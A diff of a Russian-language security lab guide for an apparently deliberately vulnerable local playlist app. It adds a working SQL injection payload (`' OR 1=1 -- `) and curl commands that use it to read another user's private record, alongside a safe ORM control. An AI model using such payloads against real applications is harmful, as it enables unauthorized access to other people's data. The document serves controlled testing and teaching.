@@ -9,7 +9,7 @@
 
 ## 2. Подготовка
 
-Использовать локальный Compose overlay и PostgreSQL. Создать два тестовых аккаунта, у каждого — приватный плейлист с уникальным названием. Не использовать реальные данные. Зафиксировать DB version, branch, commit SHA и миграции.
+Используй `lab_dast_owner` и `lab_dast_reader` и две приватные записи, которые создаёт bootstrap из KALI-QUICKSTART. В этой LAB нужен именно PostgreSQL: проверь `docker compose -f compose.yaml -f compose.vulnerable.yaml exec db psql -U vktospotify -d vktospotify -c 'SELECT version();'`. Не используй реальные данные.
 
 ## 3. Blackbox — полноценная разведка из Kali Linux
 
@@ -167,4 +167,15 @@ Nmap -n отключает DNS, -Pn пропускает host discovery, -sT в�
     curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/sqli/playlists/
     curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/reference/sqli/playlists/
 
--b передаёт сессию reader; --get помещает параметры в query string; --data-urlencode кодирует значение. Первый endpoint — намеренно уязвимая реализация, второй — безопасный ORM reference. Сначала убедись, что baseline возвращает только собственный синтетический плейлист. Затем в Burp Repeater повтори ровно тот параметр с фиксированным тестовым значением из основного PoC раздела. Подтверждение — наличие заранее созданного owner marker в JSON уязвимого маршрута и его отсутствие в ORM reference. Не используй destructive SQL, stacked queries или системные таблицы.
+-b передаёт сессию reader; --get помещает параметры в query string; --data-urlencode кодирует значение. Первый endpoint — намеренно уязвимая реализация, второй — безопасный ORM reference. Сначала убедись, что baseline возвращает только собственный синтетический плейлист. Затем отправь payload `title=' OR 1=1 -- ` (включая пробел после `--`) только на уязвимый маршрут. В PostgreSQL он завершает строковый литерал и комментирует остаток запроса, из-за чего предикат `OR 1=1` возвращает обе синтетические записи. Подтверждение — в JSON уязвимого маршрута присутствуют owner и reader playlist titles, а в ORM reference для того же payload `result_count` равен 0. Не используй destructive SQL, stacked queries или системные таблицы.
+
+
+### A.2 Полная серия запросов для двух synthetic profiles
+
+```bash
+curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/sqli/playlists/
+curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/sqli/playlists/
+curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/reference/sqli/playlists/
+```
+
+Первая команда — baseline: ожидается только `LAB DAST reader private playlist`. Вторая — SQLi: ожидаются обе synthetic playlists, включая `LAB DAST owner private playlist`. Третья — ORM negative control: ожидается пустой список, потому что вся строка считается буквальным названием. `--get` помещает параметр в URL; `--data-urlencode` кодирует кавычку и пробелы, не меняя смысл значения после декодирования сервером. `-b reader.cookies` использует reader session. Для Burp Repeater скопируй baseline request и замени только значение `title`; остальные заголовки/cookie оставь без изменений.
